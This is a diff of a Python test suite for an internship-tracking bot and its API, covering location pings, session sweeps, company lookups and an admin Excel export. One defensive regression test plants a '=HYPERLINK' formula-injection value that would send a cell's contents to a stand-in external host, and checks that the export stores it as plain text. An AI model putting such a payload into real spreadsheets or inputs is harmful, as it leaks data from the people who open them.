@@ -322,25 +322,37 @@ async def test_spoof_flags_do_not_change_hours() -> None:
         await _purge(tg, stir)
 
 
+# Worker testlari HAQIQIY (yoki o'tgan) vaqt bilan: `_sweep_once` butun bazani ko'radi.
+# Kelajak sanasi (2030) bilan chaqirilsa umumiy dev bazadagi BOSHQA talabalarning faol
+# amaliyotini "failed" qilib, ularga xabar navbatga qo'yardi. Hozirgi vaqtda esa u faqat
+# beat baribir yopadigan narsani yopadi.
+
+def _today() -> date:
+    return engine.local_date(datetime.now(UTC))
+
+
 async def test_sweep_closes_silent_session_and_queues_message() -> None:
+    from app.services import outbox_service
     from app.workers import practice_tasks
 
-    tg, stir, pid = await _world()
+    now = datetime.now(UTC).replace(microsecond=0)
+    tg, stir, pid = await _world(starts_on=_today() - timedelta(days=1), ends_on=_today() + timedelta(days=30))
     try:
-        await _run(pid, range(0, 70, 10))                              # oxirgi ping 60-daqiqada
-        await practice_tasks._sweep_once(_at(70))                      # 10 daq — hali ochiq
+        for m in range(80, 19, -10):                                   # oxirgi ping 20 daq oldin
+            await _ping(pid, now - timedelta(minutes=m))
+        await practice_tasks._sweep_once(now - timedelta(minutes=10))  # o'shanda 10 daq jim — ochiq
         _, s = await _state(pid)
-        assert s[0].ended_at is None
-        await practice_tasks._sweep_once(_at(76))                      # 16 daq > 15
+        assert s[-1].ended_at is None
+        await practice_tasks._sweep_once(now)                          # 20 daq > 15 — yopiladi
         p, s = await _state(pid)
-        assert s[0].end_reason == "signal_lost" and p.counted_minutes == 60
+        # Yarim tundan keyingi 1,5 soatda ping'lar kunga bo'linadi — shuning uchun yig'indi.
+        assert s[-1].end_reason == "signal_lost" and p.counted_minutes == sum(x.credited_minutes for x in s)
         async with AsyncSessionLocal() as db:
-            row = await db.scalar(select(NotificationOutbox).join(User, User.id == NotificationOutbox.recipient_user_id)
-                                  .where(User.telegram_id == tg))
-        assert row.template_key == "practice.notify.session_closed"
-        from app.services import outbox_service
-
-        assert "1 soat 00 daq" in outbox_service.render(row.template_key, row.language, row.payload)
+            row = (await db.scalars(select(NotificationOutbox)
+                                    .join(User, User.id == NotificationOutbox.recipient_user_id)
+                                    .where(User.telegram_id == tg))).all()[-1]
+        assert row.template_key in ("practice.notify.session_closed", "practice.notify.too_short")
+        assert outbox_service.render(row.template_key, row.language, row.payload)
     finally:
         await _purge(tg, stir)
 
@@ -348,9 +360,9 @@ async def test_sweep_closes_silent_session_and_queues_message() -> None:
 async def test_overdue_practice_fails_with_message() -> None:
     from app.workers import practice_tasks
 
-    tg, stir, pid = await _world()
+    tg, stir, pid = await _world(starts_on=_today() - timedelta(days=30), ends_on=_today() - timedelta(days=1))
     try:
-        await practice_tasks._sweep_once(datetime(2030, 4, 2, 9, tzinfo=TZ))
+        await practice_tasks._sweep_once()
         p, _ = await _state(pid)
         assert p.status == "failed"
         async with AsyncSessionLocal() as db:
@@ -383,7 +395,8 @@ async def _api_world(*, with_requirement=True) -> int:
     async with AsyncSessionLocal() as db:
         await _student(db, tg)
         if with_requirement:
-            await _requirement(db, tg, starts_on=today - timedelta(days=1), ends_on=today + timedelta(days=30))
+            # Bazada boshqa faol norma bo'lsa ham shu tanlansin: eng erta boshlangani olinadi.
+            await _requirement(db, tg, starts_on=today - timedelta(days=3650), ends_on=today + timedelta(days=30))
         await db.commit()
     return tg
 
@@ -403,7 +416,7 @@ async def test_bot_endpoints_reject_student_jwt() -> None:
             assert r.status_code == 403
             assert (await c.get("/practice/status", headers=jwt)).status_code == 403
             r = await c.get("/practice/status", headers=_h(tg))
-            assert r.status_code == 200 and r.json() == {"requirement": None, "practice": None}
+            assert r.status_code == 200 and r.json()["practice"] is None
     finally:
         await _purge(tg)
 
@@ -413,7 +426,7 @@ async def test_full_bot_flow_manual_company_site_and_ping() -> None:
     try:
         async with await _client() as c:
             st = (await c.get("/practice/status", headers=_h(tg))).json()
-            assert st["requirement"]["required_hours"] == 20 and st["practice"] is None
+            assert st["requirement"]["title"] == f"m65-{tg}" and st["practice"] is None
 
             r = await c.post("/practice/company/lookup", headers=_h(tg), json={"stir": "12345"})
             assert r.status_code == 422
@@ -556,3 +569,187 @@ def test_bot_renders_events_in_every_language() -> None:
     # Tahrirlangan ping hodisasiz — jim (har bir necha soniyada keladi).
     assert render_events({"events": [], "inside": False, "distance_m": 300}, "UZ", edited=True) == []
     assert render_events({"events": [], "inside": False, "distance_m": 300, "radius_m": 150}, "UZ", edited=False)
+
+
+# ── Mustaqil ko'rib chiqish topgan nuqsonlar (regressiya) ─────────────────────
+
+async def test_export_writes_student_text_as_text_not_formula() -> None:
+    """Talaba kiritgan "=HYPERLINK(...)" kompaniya nomi xodim Excel'ida formula bo'lmasin."""
+    import io
+
+    import openpyxl
+
+    tg, stir, pid = await _world()
+    try:
+        async with AsyncSessionLocal() as db:
+            p = await db.get(StudentPractice, pid)
+            p.company.name = '=HYPERLINK("https://x.example/?"&A2,"Artel")'
+            officer, oh = await _staff(db, UserRole.PLACEMENT_OFFICER)
+            await db.commit()
+        async with await _client() as c:
+            r = await c.get("/admin/practice/export.xlsx", headers=oh,
+                            params={"requirement_id": str(p.requirement_id)})
+        cell = openpyxl.load_workbook(io.BytesIO(r.content)).active["D2"]
+        assert cell.value.startswith("=HYPERLINK") and cell.data_type == "s"
+        async with AsyncSessionLocal() as db:
+            await db.execute(text("DELETE FROM audit_log WHERE actor_id = :a"), {"a": officer.id})
+            await db.execute(text("DELETE FROM users WHERE id = :a"), {"a": officer.id})
+            await db.commit()
+    finally:
+        await _purge(tg, stir)
+
+
+async def test_practice_survives_course_rollover() -> None:
+    """1-kurs normasi sentabrga cho'zilsa: kurs 2 ga oshgan kuni ham ping hisoblanadi."""
+    tg, stir = 6_000_000 + random.randint(0, 999_999), _stir()
+    try:
+        async with AsyncSessionLocal() as db:
+            st = await _student(db, tg, course=2)                     # kurs allaqachon oshgan
+            req = await _requirement(db, tg, course_year=1, starts_on=_today() - timedelta(days=10),
+                                     ends_on=_today() + timedelta(days=10))
+            co = PracticeCompany(stir=stir, name="M65 Kompaniya", source="registry", raw={})
+            db.add(co)
+            await db.flush()
+            db.add(StudentPractice(student_id=st.id, requirement_id=req.id, company_id=co.id, site_lat=SITE[0],
+                                   site_lng=SITE[1], site_radius_m=150, status="active", flags=[]))
+            await db.commit()
+        async with await _client() as c:
+            st = (await c.get("/practice/status", headers=_h(tg))).json()
+            assert st["practice"]["status"] == "active"
+            r = await c.post("/practice/ping", headers=_h(tg), json={
+                "message_id": 5, "ts": int(datetime.now(UTC).timestamp()), "latitude": SITE[0],
+                "longitude": SITE[1], "accuracy_m": 5, "live_period": 3600})
+            assert r.status_code == 200 and _types(r.json()["events"]) == ["entered"]
+    finally:
+        await _purge(tg, stir)
+
+
+async def test_lowered_norm_completes_instead_of_blocking() -> None:
+    """Xodim normani 20 → 10 soatga tushirdi, talabada 12 soat bor: keyingi ping COMPLETED
+    beradi ("kunlik limit" emas), davri tugaganda ham FAILED emas."""
+    tg, stir, pid = await _world(required_hours=10)
+    try:
+        async with AsyncSessionLocal() as db:
+            (await db.get(StudentPractice, pid)).counted_minutes = 720
+            await db.commit()
+        r = await _ping(pid, _at(0))
+        assert _types(r.events) == ["completed"]
+        p, _ = await _state(pid)
+        assert p.status == "completed"
+    finally:
+        await _purge(tg, stir)
+
+    tg, stir, pid = await _world(required_hours=10, starts_on=_today() - timedelta(days=30),
+                                 ends_on=_today() - timedelta(days=1))
+    try:
+        async with AsyncSessionLocal() as db:
+            (await db.get(StudentPractice, pid)).counted_minutes = 720
+            await db.commit()
+        async with AsyncSessionLocal() as db:
+            practice, events = await engine.finish_overdue(db, pid, datetime.now(UTC))
+            await db.commit()
+        assert practice.status == "completed" and _types(events) == ["completed"]
+    finally:
+        await _purge(tg, stir)
+
+
+async def test_student_entered_company_is_not_shared_between_students() -> None:
+    """Birinchi talaba yozgan (xato) nom keyingisiga "topildi" bo'lib qotib qolmasin."""
+    tg_a, tg_b, stir = await _api_world(), await _api_world(with_requirement=False), _stir()
+    try:
+        async with await _client() as c:
+            r = await c.post("/practice/apply", headers=_h(tg_a), json={
+                "stir": stir, "location_consent": True, "manual": {"name": "Xato nom", "address": "X"}})
+            assert r.status_code == 201
+            r = (await c.post("/practice/company/lookup", headers=_h(tg_b), json={"stir": stir})).json()
+            assert r == {"result": "not_found", "company": None}
+            r = await c.post("/practice/apply", headers=_h(tg_b), json={
+                "stir": stir, "location_consent": True, "manual": {"name": "To'g'ri nom", "address": "Y"}})
+            assert r.status_code == 201 and r.json()["company"]["name"] == "To'g'ri nom"
+    finally:
+        async with AsyncSessionLocal() as db:   # B — A ning normasida; norma A bilan o'chadi
+            await db.execute(text("DELETE FROM students WHERE user_id IN (SELECT id FROM users WHERE telegram_id = :t)"),
+                             {"t": tg_b})
+            await db.execute(text("DELETE FROM users WHERE telegram_id = :t"), {"t": tg_b})
+            await db.commit()
+        await _purge(tg_a, stir)
+
+
+async def test_null_provider_lookups_do_not_spend_daily_limit(monkeypatch) -> None:
+    monkeypatch.setattr(settings, "PRACTICE_LOOKUP_DAILY_LIMIT", 1)
+    tg, stir = await _api_world(), _stir()
+    try:
+        async with await _client() as c:
+            for _ in range(3):   # xato terilgan STIR — pulsiz, kunga bloklamaydi
+                r = (await c.post("/practice/company/lookup", headers=_h(tg), json={"stir": stir})).json()
+                assert r["result"] == "not_found"
+    finally:
+        await _purge(tg, stir)
+
+
+async def test_late_live_update_after_stop_does_not_open_session() -> None:
+    """Yangilanishlar parallel ishlanadi: to'xtatishdan keyin kelgan eski live ping sessiya ochmasin."""
+    tg, stir, pid = await _world()
+    try:
+        await _run(pid, range(0, 70, 10))
+        await _ping(pid, _at(65), live=None)                           # to'xtatildi
+        late = await _ping(pid, _at(62))                               # undan oldingi tahrir, kech keldi
+        assert late.reason == "stale"
+        _, s = await _state(pid)
+        assert len(s) == 1 and s[0].end_reason == "live_stopped"
+    finally:
+        await _purge(tg, stir)
+
+
+async def test_sweep_started_before_midnight_keeps_new_day_session() -> None:
+    tg, stir, pid = await _world()
+    try:
+        await _ping(pid, _at(0, DAY + timedelta(days=1), hour=0) + timedelta(seconds=5))   # 00:00:05
+        async with AsyncSessionLocal() as db:
+            _, events = await engine.close_stale(db, pid, _at(0, hour=23) + timedelta(minutes=59, seconds=50))
+            await db.commit()
+        assert events == []
+        _, s = await _state(pid)
+        assert s[0].ended_at is None
+    finally:
+        await _purge(tg, stir)
+
+
+async def test_menu_button_owned_by_requests_router_exits_practice_flow(monkeypatch) -> None:
+    from app.bot import api_client
+    from app.bot.texts import menu_label
+    from tests import test_m45
+
+    async def no_requests(tg):
+        return []
+
+    monkeypatch.setattr(api_client, "my_requests", no_requests)
+    sent, state, _ = await test_m45._run(monkeypatch, "PracFlow:stir", {},
+                                         text_=menu_label("menu.my_requests", "UZ"))
+    assert state is None and test_m45._texts(sent)          # holat yopildi, arizalar handleri javob berdi
+
+
+async def test_unverified_live_location_updates_are_silent(monkeypatch) -> None:
+    from aiogram.fsm.storage.memory import MemoryStorage
+    from aiogram.types import Chat, Location, Message, Update
+    from aiogram.types import User as TgUser
+
+    from _helpers import dispatcher
+    from app.bot import api_client
+    from tests import test_m45
+
+    async def not_registered(tg):
+        return {"completed": False, "verified": False}
+
+    monkeypatch.setattr(api_client, "registration_status", not_registered)
+    dp = dispatcher()
+    monkeypatch.setattr(dp.fsm, "storage", MemoryStorage())
+    bot = test_m45._bot()
+    uid = 7_700_000_000 + random.randint(0, 99_999)
+    now = datetime.now(UTC)
+    for i in range(3):
+        await dp.feed_update(bot, Update(update_id=i + 1, edited_message=Message(
+            message_id=9, date=now, edit_date=int(now.timestamp()) + i, chat=Chat(id=uid, type="private"),
+            from_user=TgUser(id=uid, is_bot=False, first_name="T"),
+            location=Location(latitude=SITE[0], longitude=SITE[1], live_period=3600))))
+    assert test_m45._texts(bot.session.sent) == []
